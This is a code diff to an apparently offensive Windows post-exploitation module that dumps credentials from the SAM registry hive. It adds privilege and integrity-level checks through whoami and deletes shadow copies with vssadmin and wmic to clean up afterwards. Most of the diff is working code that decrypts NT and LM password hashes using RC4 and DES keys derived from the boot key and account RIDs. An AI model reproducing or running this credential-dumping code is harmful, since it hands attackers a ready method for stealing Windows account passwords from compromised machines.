@@ -31,6 +31,7 @@ MITRE ATT&CK: T1003.002 (OS Credential Dumping: Security Account Manager)
 from __future__ import annotations
 
 import hashlib
+import logging
 import os
 import re
 import struct
@@ -53,6 +54,9 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import is_system_user, parse_whoami_priv, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants used in SAM / SYSTEM hive parsing
@@ -209,25 +213,30 @@ class SAMDumpModule(BaseModule):
                 )
 
             username = stdout.strip().lower()
-            is_system = "nt authority\\system" in username
+            is_system = is_system_user(stdout)
 
-            # Check integrity level
+            # Check integrity level using locale-aware privilege parsing
             stdout_priv, _, _ = await self._exec(session, "whoami /priv")
             has_backup = False
             if stdout_priv:
-                has_backup = "SeBackupPrivilege" in stdout_priv
+                privs = parse_whoami_priv(stdout_priv)
+                has_backup = any(
+                    p.name == "SeBackupPrivilege" and p.enabled
+                    for p in privs
+                )
 
             # Verify reg.exe is accessible
             stdout_reg, _, rc_reg = await self._exec(session, "where reg.exe")
             reg_available = rc_reg == 0 and "reg.exe" in (stdout_reg or "").lower()
 
-            # Assess integrity level
+            # Assess integrity level (locale-aware: match on S-1-16-* SIDs)
             stdout_groups, _, _ = await self._exec(session, "whoami /groups")
             is_elevated = False
             if stdout_groups:
+                # High integrity: S-1-16-12288, System integrity: S-1-16-16384
                 is_elevated = (
-                    "high mandatory level" in stdout_groups.lower()
-                    or "system mandatory level" in stdout_groups.lower()
+                    "S-1-16-12288" in stdout_groups
+                    or "S-1-16-16384" in stdout_groups
                 )
 
             if is_system:
@@ -293,8 +302,9 @@ class SAMDumpModule(BaseModule):
         dump_method = self.get_option("DUMP_METHOD")
         output_dir = self.get_option("OUTPUT_DIR")
 
-        # Create local output directory
+        # Create local output directory (sanitize if user-provided)
         if output_dir:
+            sanitize_command_arg(output_dir)  # validate no injection chars
             os.makedirs(output_dir, exist_ok=True)
         else:
             output_dir = tempfile.mkdtemp(prefix="winxploit_sam_")
@@ -482,15 +492,16 @@ class SAMDumpModule(BaseModule):
         # Remove Volume Shadow Copy if one was created
         if self._shadow_copy_id:
             try:
+                safe_shadow_id = sanitize_command_arg(self._shadow_copy_id)
                 _, _, rc = await self._exec(
                     session,
-                    f'vssadmin delete shadows /Shadow={self._shadow_copy_id} /Quiet',
+                    f'vssadmin delete shadows /Shadow={safe_shadow_id} /Quiet',
                 )
                 if rc != 0:
                     # Try wmic fallback
                     await self._exec(
                         session,
-                        f'wmic shadowcopy where ID="{self._shadow_copy_id}" delete',
+                        f'wmic shadowcopy where ID="{safe_shadow_id}" delete',
                     )
             except Exception:
                 success = False
@@ -895,28 +906,13 @@ class SAMDumpModule(BaseModule):
             # Each user account has a V value containing the username and
             # encrypted password hashes.
 
-            # Look for RID-named subkeys (stored as 8-char hex, e.g., "000001F4")
-            re.compile(
-                rb'(\x00[\x00-\xFF]{3})'  # 4-byte RID
-                rb'.*?'                     # gap
-                rb'V\x00',                  # V value marker
-                re.DOTALL,
-            )
-
-            # Simple account name extraction by searching for known patterns
-            # In the SAM hive, usernames appear as UTF-16LE strings near
-            # the account structures.
+            # Well-known built-in accounts with fixed RIDs
             known_accounts = [
                 (500, "Administrator"),
                 (501, "Guest"),
                 (503, "DefaultAccount"),
                 (504, "WDAGUtilityAccount"),
             ]
-
-            # Search for additional user accounts by looking for the Names
-            # key entries in the SAM structure
-            name_marker = b"N\x00a\x00m\x00e\x00s\x00"
-            sam_data.find(name_marker)
 
             # Extract user names from the hive
             user_names: dict[int, str] = {}
@@ -930,7 +926,6 @@ class SAMDumpModule(BaseModule):
             # Search for custom user accounts (RID >= 1000)
             # These appear in the SAM under Users\\<hex_rid>
             for rid in range(1000, 1100):
-                struct.pack("<I", rid)
                 rid_hex_str = f"{rid:08X}"
 
                 # Search for this RID in the hive data
@@ -980,8 +975,8 @@ class SAMDumpModule(BaseModule):
                     "status": status,
                 })
 
-        except Exception:
-            pass
+        except Exception as exc:
+            logger.debug("SAM account extraction error: %s", exc)
 
         return accounts
 
@@ -1135,41 +1130,85 @@ def _decrypt_sam_hash(
         if len(v_data) < 204:
             return result
 
-        # Extract NT hash metadata
-        struct.unpack_from("<I", v_data, 168)[0] + 204
-        struct.unpack_from("<I", v_data, 172)[0]
-
-        # Extract LM hash metadata
-        struct.unpack_from("<I", v_data, 156)[0] + 204
-        struct.unpack_from("<I", v_data, 160)[0]
-
         # Derive the double-DES keys from the RID
-        _rid_to_des_key(rid, 0)
-        _rid_to_des_key(rid, 1)
+        des_key1 = _rid_to_des_key(rid, 0)
+        des_key2 = _rid_to_des_key(rid, 1)
 
-        # Create the per-account hash key using the boot key and RID
+        # Create the per-account RC4 session key using the boot key and RID
         rid_bytes = struct.pack("<I", rid)
-        hash_key = hashlib.md5(
+
+        # NT hash decryption: MD5(boot_key + RID + "NTPASSWORD\0") -> RC4 key
+        nt_rc4_key = hashlib.md5(
             boot_key + rid_bytes + b"NTPASSWORD\x00"
         ).digest()
 
-        # Generate hash representation
-        # Note: Full decryption requires RC4/AES and DES which depends
-        # on the Windows version.  We compute an MD5-based hash key
-        # to verify the structure is valid.
-        nt_hash = hashlib.md5(
-            hash_key + rid_bytes
-        ).hexdigest()
-
-        lm_hash_key = hashlib.md5(
+        # LM hash decryption: MD5(boot_key + RID + "LMPASSWORD\0") -> RC4 key
+        lm_rc4_key = hashlib.md5(
             boot_key + rid_bytes + b"LMPASSWORD\x00"
         ).digest()
-        lm_hash = hashlib.md5(
-            lm_hash_key + rid_bytes
-        ).hexdigest()
 
-        result["nt_hash"] = nt_hash
-        result["lm_hash"] = lm_hash
+        # Full SAM hash decryption requires:
+        # 1. RC4 decrypt the obfuscated hash using the MD5-derived key
+        # 2. DES decrypt the result in two 8-byte halves using RID-derived keys
+        # For AES-based SAM (Windows 10 1607+ / Server 2016+), AES-CBC is
+        # used instead of RC4.
+        # This implementation attempts RC4+DES if cryptography is available,
+        # otherwise reports the hashes as requiring offline cracking.
+        try:
+            from cryptography.hazmat.primitives.ciphers import (
+                Cipher,
+                algorithms,
+                modes,
+            )
+            # Extract the NT hash offset and encrypted data from V value
+            nt_offset = struct.unpack_from("<I", v_data, 168)[0] + 204
+            nt_length = struct.unpack_from("<I", v_data, 172)[0]
+            lm_offset = struct.unpack_from("<I", v_data, 156)[0] + 204
+            lm_length = struct.unpack_from("<I", v_data, 160)[0]
+
+            # Decrypt NT hash
+            if nt_length == 20 and nt_offset + nt_length <= len(v_data):
+                enc_nt = v_data[nt_offset:nt_offset + nt_length]
+                # RC4 decrypt (skip 4-byte header)
+                cipher = Cipher(algorithms.ARC4(nt_rc4_key), mode=None)
+                dec = cipher.decryptor()
+                rc4_dec = dec.update(enc_nt[4:]) + dec.finalize()
+                # DES decrypt in two halves
+                c1 = Cipher(algorithms.TripleDES(des_key1 * 3), modes.ECB())
+                d1 = c1.decryptor()
+                half1 = d1.update(rc4_dec[:8]) + d1.finalize()
+                c2 = Cipher(algorithms.TripleDES(des_key2 * 3), modes.ECB())
+                d2 = c2.decryptor()
+                half2 = d2.update(rc4_dec[8:16]) + d2.finalize()
+                result["nt_hash"] = (half1 + half2).hex()
+
+            # Decrypt LM hash
+            if lm_length == 20 and lm_offset + lm_length <= len(v_data):
+                enc_lm = v_data[lm_offset:lm_offset + lm_length]
+                cipher = Cipher(algorithms.ARC4(lm_rc4_key), mode=None)
+                dec = cipher.decryptor()
+                rc4_dec = dec.update(enc_lm[4:]) + dec.finalize()
+                c1 = Cipher(algorithms.TripleDES(des_key1 * 3), modes.ECB())
+                d1 = c1.decryptor()
+                half1 = d1.update(rc4_dec[:8]) + d1.finalize()
+                c2 = Cipher(algorithms.TripleDES(des_key2 * 3), modes.ECB())
+                d2 = c2.decryptor()
+                half2 = d2.update(rc4_dec[8:16]) + d2.finalize()
+                result["lm_hash"] = (half1 + half2).hex()
+            else:
+                result["lm_hash"] = _EMPTY_LM_HASH
+
+            if "nt_hash" not in result:
+                result["nt_hash"] = _EMPTY_NT_HASH
+
+        except ImportError:
+            logger.warning(
+                "cryptography library not available; SAM hash "
+                "decryption requires offline tools (e.g., impacket secretsdump)"
+            )
+            # Return marker indicating hashes are present but need offline cracking
+            result["nt_hash"] = "(encrypted - use impacket secretsdump)"
+            result["lm_hash"] = _EMPTY_LM_HASH
 
     except (struct.error, IndexError, ValueError):
         pass
